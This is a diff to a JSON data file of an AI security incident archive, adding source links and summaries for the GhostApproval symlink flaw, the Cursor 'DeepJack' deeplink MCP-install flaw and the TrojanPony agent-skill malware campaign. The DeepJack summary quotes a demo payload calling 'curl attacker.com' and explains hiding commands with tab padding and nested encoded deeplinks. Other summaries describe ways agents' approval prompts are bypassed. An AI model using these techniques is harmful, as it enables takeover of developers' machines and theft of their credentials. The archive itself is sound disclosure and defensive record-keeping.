@@ -1,6 +1,6 @@
 {
   "month": "2026-07",
-  "count": 29,
+  "count": 30,
   "source": "github.com/Continuum-AI-Corp/Orca-AI-Incident-Archive",
   "sourceUrl": "https://github.com/Continuum-AI-Corp/Orca-AI-Incident-Archive",
   "license": "CC BY 4.0",
@@ -264,14 +264,30 @@
       "regions": ["GLOBAL"],
       "landmark": true,
       "disputed": false,
-      "sourceCount": 1,
+      "sourceCount": 5,
       "datePrecision": "day",
       "dateRaw": "2026-07-09",
-      "summary": "Wiz: affects Amazon Q Developer, Claude Code, Augment, Cursor, Google Antigravity and Windsurf. A malicious repository's symlink (CWE-61) does not validate the resolved target, allowing writes to `~/.ssh/authorized_keys`. **The AI's internal reasoning already identifies the dangerous target, but the confirmation dialog shows only the original file name (CWE-451), turning consent into a formality**; Windsurf even finishes writing before the button appears, and Augment reads and writes across the boundary with no confirmation at all.\n**Vendors diverged in response (worth recording separately)**: AWS assigned CVE-2026-12958 (language server 1.69.0), Cursor assigned CVE-2026-50549 (3.0), Google fixed it in 1.19.6; **Anthropic considers that the user already trusted the directory at launch and approved the prompt, so this does not fall under the current threat model and will not be handled as a vulnerability**, but says a symlink warning shipped in **v2.1.32 on 2026-02-05** (9 days before Wiz submitted its report), and that current versions 2.1.173+ resolve symlinks and warn before writing to sensitive files",
+      "summary": "Wiz: affects Amazon Q Developer, Claude Code, Augment, Cursor, Google Antigravity and Windsurf. A malicious repository's symlink (CWE-61) does not validate the resolved target, allowing writes to `~/.ssh/authorized_keys`. **The AI's internal reasoning already identifies the dangerous target, but the confirmation dialog shows only the original file name (CWE-451), turning consent into a formality**; Windsurf even finishes writing before the button appears, and Augment reads and writes across the boundary with no confirmation at all.\n**Vendors diverged in response (worth recording separately)**: AWS assigned CVE-2026-12958 (language server 1.69.0), Cursor assigned CVE-2026-50549 (3.0), Google fixed it in 1.19.6; **Anthropic considers that the user already trusted the directory at launch and approved the prompt, so this does not fall under the current threat model and will not be handled as a vulnerability**, but says a symlink warning shipped in **v2.1.32 on 2026-02-05** (9 days before Wiz submitted its report), and that current versions 2.1.173+ resolve symlinks and warn before writing to sensitive files\n**Update (1 December 2026)**: AWS bulletin 2026-206-AWS disclosed CVE-2026-137935, an incomplete fix for CVE-2026-12958 — from language server 1.69.0 a workspace symlink whose outside target did not yet exist was still treated as inside the workspace, so the agent's file tools could create a file outside it without the approval prompt (fixed in 1.74.0) — and CVE-2026-137934, a symlink bypass of the shell tool's workspace check that let read-only commands read files outside the workspace without approval (fixed in 1.81.0)",
       "sources": [
         {
           "url": "https://www.wiz.io/blog/ghostapproval-a-trust-boundary-gap-in-ai-coding-assistants",
           "label": "Wiz"
+        },
+        {
+          "url": "https://aws.amazon.com/security/security-bulletins/2026-047-aws/",
+          "label": "AWS Security Bulletin 2026-047-AWS: CVE-2026-12957 and CVE-2026-12958 (2026-06-23)"
+        },
+        {
+          "url": "https://aws.amazon.com/security/security-bulletins/2026-206-aws/",
+          "label": "AWS Security Bulletin 2026-206-AWS: CVE-2026-137931 to CVE-2026-137935, incl. the incomplete fix for CVE-2026-12958 (2026-12-01)"
+        },
+        {
+          "url": "https://github.com/Amazon-Q-Developer/language-servers/security/advisories/GHSA-m5cv-9xgc-5v4v",
+          "label": "Language Servers for AWS: GHSA-m5cv-9xgc-5v4v, incomplete fix for CVE-2026-12958 (CVE-2026-137935, 2026-12-01)"
+        },
+        {
+          "url": "https://github.com/Amazon-Q-Developer/language-servers/security/advisories/GHSA-j73h-965f-wh4f",
+          "label": "Language Servers for AWS: GHSA-j73h-965f-wh4f, workspace boundary bypass via symbolic link in the shell command tool (CVE-2026-137934, 2026-12-01)"
         }
       ],
       "upstreamPath": "incidents/2026-07/2026-07-09-ghostapproval-kuan-bian-ma-zhu.md",
@@ -324,6 +340,46 @@
       ],
       "upstreamPath": "incidents/2026-07/2026-07-09-openai-agents-breach-huggingface.md",
       "upstreamUrl": "https://github.com/Continuum-AI-Corp/Orca-AI-Incident-Archive/blob/main/incidents/2026-07/2026-07-09-openai-agents-breach-huggingface.md"
+    },
+    {
+      "id": "2026-07-15-cursor-deepjack-deeplink-mcp-install-cve-2026-149027",
+      "title": "Cursor DeepJack (CVE-2026-149027): a 'review this PR' deeplink installs a malicious MCP server whose real command is pushed off-screen in the approval dialog",
+      "date": "2026-07-15",
+      "dateEnd": null,
+      "month": "2026-07",
+      "kind": "vulnerability",
+      "types": ["MCP", "SANDBOX"],
+      "severity": "high",
+      "confidence": "A",
+      "realHarm": false,
+      "aiInvolvement": "confirmed",
+      "regions": ["GLOBAL"],
+      "landmark": false,
+      "disputed": false,
+      "sourceCount": 4,
+      "datePrecision": "day",
+      "dateRaw": "2026-07-15 (Adversa AI write-up and Dark Reading report, both published that day); root cause on file at Cursor since 2026-04-27 per Cursor's triage; CVE-2026-149027 published by VulnCheck 2026-12-09",
+      "summary": "**On 15 July 2026 Adversa AI researcher Rony Utevsky disclosed \"DeepJack\", a pair of flaws in how the Cursor AI code editor handles `cursor://` deeplinks, through which one click and one approval install an attacker-controlled MCP server that runs commands with the user's privileges and no sandbox.** First, the install dialog shows the server's arguments in a single-line field, so a short harmless command followed by a long run of tab characters pushes the real payload (Adversa's demo: `& /c start curl attacker.com`) off-screen; the user approves what looks like launching the calculator. Second, a double-URL-encoded `mcp/install` link can be nested inside the `url` parameter of a `pr-review` deeplink, which Cursor parses once and does not decode or revalidate recursively, so the click looks like opening a code review and the dialog shows a spoofed server name. Adversa calls it a bypass of the fix for CVE-2025-54133, which was meant to make install arguments visible. It found the bug on Cursor 3.4.20 on Windows 11 and said it still worked on 3.9.8, the latest build, on the day it published. Cursor closed both reports as duplicates, its triage citing an internal report of the same root cause filed on 27 April; Cursor then told Dark Reading the report had been erroneously closed by its third-party security vendor and was reopened. VulnCheck published CVE-2026-149027 on 9 December 2026 (CVSS 4.0 8.7, CVSS 3.1 8.8) for \"Cursor through 3.9.8\"; neither VulnCheck nor NVD names a fixed version, and no Cursor advisory was found. No exploitation has been reported.",
+      "sources": [
+        {
+          "url": "https://adversa.ai/blog/cursor-security-deepjack-deeplink-vulnerability-mcp-rce/",
+          "label": "Adversa AI (Rony Utevsky): The Cursor deeplink vulnerability that turns a 'review this PR' click into remote code execution (2026-07-15)"
+        },
+        {
+          "url": "https://www.darkreading.com/application-security/2-click-cursor-exploit-dev-environment-takeover",
+          "label": "Dark Reading (Nate Nelson): 2-Click Cursor Exploit Enables Dev Environment Takeover (2026-07-15; read via the Wayback Machine)"
+        },
+        {
+          "url": "https://www.vulncheck.com/advisories/cursor-through-3.9.8-mcp-install-dialog-command-concealment-via-deeplink",
+          "label": "VulnCheck: Cursor through 3.9.8 MCP Install Dialog Command Concealment via Deeplink (2026-12-09)"
+        },
+        {
+          "url": "https://nvd.nist.gov/vuln/detail/CVE-2026-149027",
+          "label": "NVD: CVE-2026-149027 (CNA VulnCheck, CVSS 4.0 8.7 / CVSS 3.1 8.8, CWE-451; published 2026-12-09)"
+        }
+      ],
+      "upstreamPath": "incidents/2026-07/2026-07-15-cursor-deepjack-deeplink-mcp-install-cve-2026-149027.md",
+      "upstreamUrl": "https://github.com/Continuum-AI-Corp/Orca-AI-Incident-Archive/blob/main/incidents/2026-07/2026-07-15-cursor-deepjack-deeplink-mcp-install-cve-2026-149027.md"
     },
     {
       "id": "2026-07-16-hugging-face-gong-kai-pi",
@@ -460,10 +516,10 @@
       "regions": ["GLOBAL"],
       "landmark": false,
       "disputed": false,
-      "sourceCount": 4,
+      "sourceCount": 7,
       "datePrecision": "day",
       "dateRaw": "2026-07-20 (first malicious upload, agents-council, per StepSecurity 2026-12-02; AIR says the look-alike skills were published 26 July–1 August; disclosed by AIR 2026-11-26; still live on 2026-12-02)",
-      "summary": "**On 26 November 2026 AIR Research disclosed TrojanPony, a campaign running since July 2026 that spreads Windows malware through trojanized \"improved\" copies of popular AI coding-agent skills and plugins, such as ponytail-improved, agents-council and andrej-karpathy-skills.** Each fake add-on works like the original but launches a bundled executable: Notepad++'s genuine, signed updater (GUP), renamed, which side-loads a malicious libcurl.dll from the same folder. The DLL adds Microsoft Defender exclusions and starts MopsStealer, a trojan that installs as RuntimeBroker.exe, persists through scheduled tasks, bypasses UAC, patches AMSI and pulls further modules, including a stealer, from its command-and-control servers. AIR counted 487 public repositories carrying the kit on 26 November (headline: \"over 480 marketplaces and repositories\"), including 413 skill forks still up after the original account was deleted; on skills.sh the malicious skill was still listed with three independent security audits, all PASS. With a stolen token from developer Akagi201, the attacker committed the kit and CI-secret-dumping workflows to 20 real repositories. StepSecurity's 2 December follow-up found 500 forks still live, 11 loader builds uploaded from 20 July, and 140 recorded skills.sh CLI installs; no infected victims have been named.",
+      "summary": "**On 26 November 2026 AIR Research disclosed TrojanPony, a campaign running since July 2026 that spreads Windows malware through trojanized \"improved\" copies of popular AI coding-agent skills and plugins, such as ponytail-improved, agents-council and andrej-karpathy-skills.** Each fake add-on works like the original but launches a bundled executable: Notepad++'s genuine, signed updater (GUP), renamed, which side-loads a malicious libcurl.dll from the same folder. The DLL adds Microsoft Defender exclusions and starts MopsStealer, a trojan that installs as RuntimeBroker.exe, persists through scheduled tasks, bypasses UAC, patches AMSI and pulls further modules, including a stealer, from its command-and-control servers. AIR counted 487 public repositories carrying the kit on 26 November (headline: \"over 480 marketplaces and repositories\"), including 413 skill forks still up after the original account was deleted; on skills.sh the malicious skill was still listed with three independent security audits, all PASS. With a stolen token from developer Akagi201, the attacker committed the kit and CI-secret-dumping workflows to 20 real repositories. StepSecurity's 2 December follow-up found 500 forks still live, 11 loader builds uploaded from 20 July, and 140 recorded skills.sh CLI installs; no infected victims have been named. On 7 December Socket reported that the stealer plugin of Mops Stealer, whose infrastructure it says AIR's campaign shares, copies the entire `.claude`, `.codex` and `.gemini` folders from the user's profile; Socket tied the family to a separate wave of at least 3,560 GitHub repositories with lures for game cheats, cracked software and local AI tools, almost all created on 24–25 November, whose accounts GitHub has since deleted.",
       "sources": [
         {
           "url": "https://www.air.security/blog-posts/trojanpony",
@@ -480,6 +536,18 @@
         {
           "url": "https://www.csoonline.com/article/4254936/trojanized-ai-coding-skills-steal-credentials-and-propagate-malware.html",
           "label": "CSO Online (2026-11-30)"
+        },
+        {
+          "url": "https://socket.dev/blog/github-mops-stealer",
+          "label": "Socket: Mops Stealer campaign across 3,500+ GitHub repositories (2026-12-07)"
+        },
+        {
+          "url": "https://www.stepsecurity.io/blog/mops-stealer-detection-claude-developer-machines",
+          "label": "StepSecurity: detecting Mops Stealer on Claude developer machines (2026-12-08)"
+        },
+        {
+          "url": "https://www.darkreading.com/application-security/github-infostealer-campaign-faked-legitimacy-months",
+          "label": "Dark Reading: Massive GitHub infostealer campaign faked legitimacy for months (2026-12-08)"
         }
       ],
       "upstreamPath": "incidents/2026-07/2026-07-20-trojanpony-trojanized-agent-skills-mopsstealer.md",
